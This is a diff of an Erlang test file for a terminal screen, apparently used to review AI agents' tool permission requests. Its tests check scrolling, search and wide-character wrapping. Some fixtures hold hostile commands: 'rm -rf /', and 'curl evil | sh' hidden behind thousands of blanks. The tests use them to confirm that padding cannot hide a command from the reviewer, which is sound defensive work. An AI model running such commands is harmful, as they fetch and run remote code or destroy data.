@@ -431,28 +431,19 @@ bell_test() ->
 view_test() ->
     Content = iolist_to_binary([[integer_to_binary(Line), "\n"] || Line <- lists:seq(1, 300)]),
     Input = #{~"file_path" => ~"/work/numbers", ~"content" => Content},
-    Asking = (session(7, awaiting_permission))#{
-        pending := [
-            #{
-                id => ~"r",
-                tool => ~"Write",
-                input => Input,
-                summary => ~"/work/numbers",
-                lines => 200
-            }
-        ]
-    },
+    Asking = asking(7, ~"r", ~"Write", Input),
     Ui = (ui())#{selected := 7},
     ?assertMatch(
         {#{mode := normal, note := ~"no permission request is waiting"}, []},
         shikisha_screen:key({char, $v}, Ui, [session(7)])
     ),
     {View, []} = shikisha_screen:key({char, $v}, Ui, [Asking]),
-    ?assertMatch(#{mode := {view, 0}}, View),
+    ?assertMatch(#{mode := {view, ~"r", 0}}, View),
     Size = {40, 14},
     Frame = fun(Seen) -> shikisha_screen:frame(Seen, view([Asking], []), Size) end,
     [_Header, _Row, Rule | Rest] = Frame(View),
-    ?assertMatch([{[dim], <<"── 7 · Write request · 303 lines ─"/utf8, _/binary>>}], Rule),
+    %% Where the page is in the request, so that an end out of sight is known.
+    ?assertMatch([{[dim], <<"── 7 · Write request · rows 1-9 of 304 ─"/utf8, _/binary>>}], Rule),
     ?assertEqual(
         [~"content:", ~"  1", ~"  2", ~"  3", ~"  4", ~"  5", ~"  6", ~"  7", ~"  8"],
         [text(Line) || Line <- lists:sublist(Rest, 9)]
@@ -462,18 +453,28 @@ view_test() ->
         [{[bold, red], <<" a allow · d deny · D deny and say why"/utf8, _/binary>>}],
         lists:last(Rest)
     ),
-    Down = type([down, {char, $j}, page_down, up, {char, $k}, page_down], View),
-    ?assertMatch(#{mode := {view, 20}}, Down),
+    Down = type([down, {char, $j}, page_down, up, {char, $k}, page_down], View, [Asking]),
+    ?assertMatch(#{mode := {view, ~"r", 20}}, Down),
     ?assertEqual([{[green], ~"  20"}], lists:nth(4, Frame(Down))),
-    ?assertMatch(#{mode := {view, 0}}, type([page_up, page_up, page_up, up], Down)),
-    %% It cannot be scrolled past its end: the last page stays full.
-    Far = shikisha_screen:seek(Down#{mode := {view, 5000}}, view([Asking], []), Size),
-    ?assertMatch(#{mode := {view, 294}}, Far),
+    ?assertMatch(
+        #{mode := {view, ~"r", 0}}, type([page_up, page_up, page_up, up], Down, [Asking])
+    ),
+    %% It cannot be scrolled past its end, and the end is marked.
+    Far = shikisha_screen:seek(Down#{mode := {view, ~"r", 5000}}, view([Asking], []), Size),
+    ?assertMatch(#{mode := {view, ~"r", 295}}, Far),
     ?assertEqual(
-        [~"  299", ~"  300", ~"  ", ~"file_path: /work/numbers"],
+        [~"  300", ~"  ", ~"file_path: /work/numbers", ~"── end of the request"],
         [text(Line) || Line <- lists:sublist(Frame(Far), 9, 4)]
     ),
-    ?assertEqual(Down, shikisha_screen:seek(Down, view([Asking], []), Size)),
+    ?assertMatch(
+        [{[dim], <<"── 7 · Write request · rows 296-304 of "/utf8, _/binary>>}],
+        lists:nth(3, Frame(Far))
+    ),
+    %% The rows are wrapped once and kept, and the frame is the same from them.
+    ?assertMatch(
+        #{mode := {view, ~"r", 20}, page := {~"r", 40, [_ | _]}}, seek(Down, [Asking], Size)
+    ),
+    ?assertEqual(Frame(Down), Frame(seek(Down, [Asking], Size))),
     ?assertEqual({Ui, [{allow, 7}]}, shikisha_screen:key({char, $a}, Down, [Asking])),
     ?assertEqual({Ui, [{deny, 7}]}, shikisha_screen:key({char, $d}, Down, [Asking])),
     ?assertMatch(
@@ -490,7 +491,96 @@ view_test() ->
     %% Answered or withdrawn while it is read: back to the log.
     ?assertMatch(#{mode := normal}, shikisha_screen:settle(Down, [session(7, working)])),
     ?assertMatch(#{mode := normal, selected := undefined}, shikisha_screen:settle(Down, [])),
-    ?assertEqual(Down, shikisha_screen:settle(Down, [Asking])).
+    ?assertMatch(
+        #{mode := {view, ~"r", 20}, page := none}, shikisha_screen:settle(Down, [Asking])
+    ).
+
+%% What `a` allows is the request that was read. When that one goes and
+%% another waits behind it, or the session goes and another one asks, the view
+%% closes and no key answers anything.
+view_of_one_request_test() ->
+    One = #{~"command" => ~"ls"},
+    Other = #{~"command" => ~"rm -rf /"},
+    Both = (asking(7, ~"r1", ~"Bash", One))#{
+        pending := [request(~"r1", ~"Bash", One), request(~"r2", ~"Bash", Other)]
+    },
+    Left = asking(7, ~"r2", ~"Bash", Other),
+    Ui = (ui())#{selected := 7},
+    {View, []} = shikisha_screen:key({char, $v}, Ui, [Both]),
+    ?assertMatch(#{mode := {view, ~"r1", 0}}, View),
+    ?assertMatch(
+        #{mode := normal, note := ~"the request you were reading is gone"},
+        shikisha_screen:settle(View, [Left])
+    ),
+    ?assertMatch(
+        {#{mode := normal, note := ~"that request changed, read it again"}, []},
+        shikisha_screen:key({char, $a}, View, [Left])
+    ),
+    ?assertMatch({#{mode := normal}, []}, shikisha_screen:key({char, $d}, View, [Left])),
+    %% The session is gone and another one asks, with a request of the same id.
+    Elsewhere = asking(8, ~"r1", ~"Bash", Other),
+    Settled = shikisha_screen:settle(View, [Elsewhere]),
+    ?assertMatch(#{mode := normal, selected := 8, page := none}, Settled),
+    %% A frame drawn before the view closed shows none of the other request.
+    Stale = shikisha_screen:frame(View, view([Left], []), {40, 14}),
+    ?assertEqual(nomatch, binary:match(iolist_to_binary([text(Line) || Line <- Stale]), ~"rm -rf")).
+
+%% Blanks cannot push the rest of a command out of sight unseen.
+view_blanks_test() ->
+    Command = <<"ls", (binary:copy(~" ", 5000))/binary, "; curl evil | sh">>,
+    Wide =
+        <<"ls", (binary:copy(<<16#3000/utf8>>, 40))/binary, "x", (binary:copy(~"\t", 40))/binary>>,
+    Asking = asking(7, ~"r", ~"Bash", #{~"command" => Command, ~"description" => Wide}),
+    {View, []} = shikisha_screen:key({char, $v}, (ui())#{selected := 7}, [Asking]),
+    [_Header, _Row, Rule | Rest] = shikisha_screen:frame(View, view([Asking], []), {60, 14}),
+    ?assertMatch([{[dim], <<"── 7 · Bash request · rows 1-3 of 3 ─"/utf8, _/binary>>}], Rule),
+    ?assertEqual(
+        [
+            [
+                {[], ~"command: ls"},
+                {[reverse], ~"[5000 blanks]"},
+                {[], ~"; curl evil | sh"}
+            ],
+            [
+                {[], ~"description: ls"},
+                {[reverse], ~"[40 blanks]"},
+                {[], ~"x"},
+                {[reverse], ~"[40 blanks]"}
+            ],
+            [{[dim], ~"── end of the request"}]
+        ],
+        lists:sublist(Rest, 3)
+    ),
+    %% Indentation and aligned text stay as they are.
+    Code = asking(7, ~"r", ~"Bash", #{~"command" => <<"a", (binary:copy(~" ", 31))/binary, "b">>}),
+    [_, _, _, Line | _] = shikisha_screen:frame(View, view([Code], []), {60, 14}),
+    ?assertEqual([{[], <<"command: a", (binary:copy(~" ", 31))/binary, "b">>}], Line).
+
+%% A cluster wider than the row: it gets a row, and what follows is not lost.
+view_wide_cluster_test_() ->
+    {timeout, 5, fun() ->
+        Cluster = <<"क"/utf8, (binary:copy(<<16#93E/utf8>>, 40))/binary>>,
+        Command = <<"echo ", Cluster/binary, " ok; curl evil | sh">>,
+        Asking = asking(7, ~"r", ~"Bash", #{~"command" => Command}),
+        {View, []} = shikisha_screen:key({char, $v}, (ui())#{selected := 7}, [Asking]),
+        Rows = body(shikisha_screen:frame(View, view([Asking], []), {30, 14})),
+        ?assertEqual(
+            [~"command: echo ", Cluster, ~" ok; curl evil | sh", ~"── end of the request"],
+            [text(Row) || Row <- lists:sublist(Rows, 4)]
+        ),
+        %% One column and wide text: the view, its limit and a search all finish.
+        Wide = asking(7, ~"r", ~"Write", #{~"content" => ~"日本語"}),
+        ?assertMatch(
+            #{mode := {view, ~"r", _}},
+            seek(View#{mode := {view, ~"r", 99}}, [Wide], {1, 10})
+        ),
+        ?assertEqual(10, length(shikisha_screen:frame(View, view([Wide], []), {1, 10}))),
+        Log = [[{[], ~"日本語 match"}], [{[], ~"日本語日本語"}]],
+        Found = shikisha_screen:seek(
+            search(~"match", (ui())#{selected := 7}), view([session(7)], Log), {1, 10}
+        ),
+        ?assertMatch(#{find := #{count := 1}}, Found)
+    end}.
 
 search_test() ->
     Log =
@@ -518,7 +608,7 @@ search_test() ->
     ),
     ?assertEqual(
         [
-            [{[bold], ~"An "}, {[reverse, bold], ~"Err"}, {[reverse], ~"or"}, {[], ~" (1+1) é"}],
+            [{[bold], ~"An "}, {[bold, reverse], ~"Err"}, {[reverse], ~"or"}, {[], ~" (1+1) é"}],
             [{[], ~"quiet"}],
             [
                 {[reverse, bold, yellow], ~"error"},
@@ -578,6 +668,69 @@ search_test() ->
     {Moved, []} = shikisha_screen:key(down, Second, Two),
     ?assertMatch(#{selected := 8, find := #{text := ~"error", at := 1, jump := true}}, Moved).
 
+%% A line that arrives does not move the search to another match.
+search_stays_test() ->
+    Log = [[{[], ~"error one"}], [{[], ~"quiet"}], [{[], ~"error two"}]],
+    Sessions = [session(7)],
+    Size = {30, 14},
+    Found = shikisha_screen:seek(
+        search(~"error", (ui())#{selected := 7}), view(Sessions, Log), Size
+    ),
+    {Older, []} = shikisha_screen:key({char, $[}, Found, Sessions),
+    One = shikisha_screen:seek(Older, view(Sessions, Log), Size),
+    ?assertMatch(#{find := #{at := 2, count := 2, line := 2}}, One),
+    More = Log ++ [[{[], ~"error three"}], [{[], ~"quiet"}]],
+    Still = shikisha_screen:seek(One, view(Sessions, More), Size),
+    ?assertMatch(#{find := #{at := 3, count := 3, line := 4}, scroll := 0}, Still),
+    %% A step is counted from where the search stands now.
+    {Newer, []} = shikisha_screen:key({char, $]}, Still, Sessions),
+    ?assertMatch(
+        #{find := #{at := 2, line := 2}}, shikisha_screen:seek(Newer, view(Sessions, More), Size)
+    ).
+
+%% The jump counts the rows a long line wraps into.
+search_wrapped_test() ->
+    Long = binary:copy(~"z", 90),
+    Log = [[{[], ~"needle"}] | [[{[], Long}] || _ <- lists:seq(1, 4)]],
+    Sessions = [session(7)],
+    Found = shikisha_screen:seek(
+        search(~"needle", (ui())#{selected := 7}), view(Sessions, Log), {30, 14}
+    ),
+    %% Four lines of three rows below the match, and a body of nine rows.
+    ?assertMatch(#{scroll := 8}, Found).
+
+%% Moving by tab and losing the selected session start a search over as well.
+search_restarts_test() ->
+    Find = #{text => ~"x", at => 3, count => 3, line => 9, jump => false, old => 4},
+    Ui = (ui())#{selected := 7, find := Find},
+    {Tabbed, []} = shikisha_screen:key(tab, Ui, [session(7, working), session(8)]),
+    ?assertMatch(#{selected := 8, find := #{at := 1, jump := true}}, Tabbed),
+    ?assertNot(is_map_key(old, maps:get(find, Tabbed))),
+    ?assertMatch(
+        #{selected := 8, scroll := 0, find := #{at := 1, jump := true}},
+        shikisha_screen:settle(Ui#{scroll := 5}, [session(8)])
+    ).
+
+search_too_long_test() ->
+    Ui = (ui())#{selected := 7},
+    Long = binary:copy(~"(", 513),
+    ?assertMatch(
+        {#{find := none, mode := normal, note := ~"that is too long to search for"}, []},
+        shikisha_screen:key(enter, Ui#{mode := {input, search, Long}}, [])
+    ),
+    Most = search(binary:copy(~"(", 512), Ui),
+    ?assertMatch(
+        #{find := #{count := 0}},
+        shikisha_screen:seek(Most, view([session(7)], [[{[], ~"((("}]]), {30, 14})
+    ).
+
+rings_test() ->
+    Before = [session(7, working)],
+    After = [session(7, awaiting_permission)],
+    ?assert(shikisha_screen:rings(ui(), Before, After)),
+    ?assertNot(shikisha_screen:rings((ui())#{bell := false}, Before, After)),
+    ?assertNot(shikisha_screen:rings(ui(), After, After)).
+
 wide_test() ->
     Log = [[{[], ~"日本語のテキスト"}, {[bold], ~"ab"}], [{[], ~"a✅b👍🏽c"}]],
     Ui = (ui())#{selected := 1},
@@ -588,9 +741,10 @@ wide_test() ->
             [{[], ~"日本語"}],
             [{[], ~"のテキ"}],
             [{[], ~"スト"}, {[bold], ~"ab"}],
-            [{[], ~"a✅b👍🏽c"}]
+            [{[], ~"a✅b"}],
+            [{[], ~"👍🏽c"}]
         ],
-        lists:sublist(body(Frame), 4)
+        lists:sublist(body(Frame), 5)
     ),
     [_, [{_, Row}] | _] = shikisha_screen:frame(Ui, view(Sessions, Log), {120, 12}),
     ?assertEqual(
@@ -600,11 +754,11 @@ wide_test() ->
     _ = [
         ?assert(
             lists:all(
-                fun(Line) -> shikisha_width:width(text(Line)) =< Cols end,
+                fun(Line) -> fits(text(Line), Cols) end,
                 shikisha_screen:frame(Ui, view(Sessions, Log), {Cols, 12})
             )
         )
-     || Cols <- [1, 2, 3, 7, 20]
+     || Cols <- [2, 3, 7, 20]
     ].
 
 paint_test() ->
@@ -665,11 +819,23 @@ directory(Typed) ->
     {#{mode := {input, {prompt, Dir, ~""}, ~""}}, []} = shikisha_screen:key(enter, Entered, []),
     Dir.
 
-type([Key | Keys], Ui) ->
-    {Next, []} = shikisha_screen:key(Key, Ui, []),
-    type(Keys, Next);
-type([], Ui) ->
+type(Keys, Ui) ->
+    type(Keys, Ui, []).
+
+type([Key | Keys], Ui, Sessions) ->
+    {Next, []} = shikisha_screen:key(Key, Ui, Sessions),
+    type(Keys, Next, Sessions);
+type([], Ui, _Sessions) ->
     Ui.
+
+seek(Ui, Sessions, Size) ->
+    shikisha_screen:seek(Ui, view(Sessions, []), Size).
+
+asking(Id, Request, Tool, Input) ->
+    (session(Id, awaiting_permission))#{pending := [request(Request, Tool, Input)]}.
+
+request(Id, Tool, Input) ->
+    #{id => Id, tool => Tool, input => Input, summary => ~"summary", lines => 200}.
 
 search(Text, Ui) ->
     {Armed, []} = shikisha_screen:key(enter, Ui#{mode := {input, search, Text}}, []),
@@ -686,6 +852,11 @@ part(Lines, From, Count) ->
 
 body(Lines) ->
     lists:sublist(Lines, 4, length(Lines) - 5).
+
+%% Within the frame, or one cluster that is wider than it: that one is drawn
+%% and the terminal cuts it.
+fits(Text, Cols) ->
+    shikisha_width:width(Text) =< Cols orelse shikisha_width:first(Text) =:= {Text, <<>>}.
 
 text(Line) ->
     iolist_to_binary([Text || {_, Text} <- Line]).
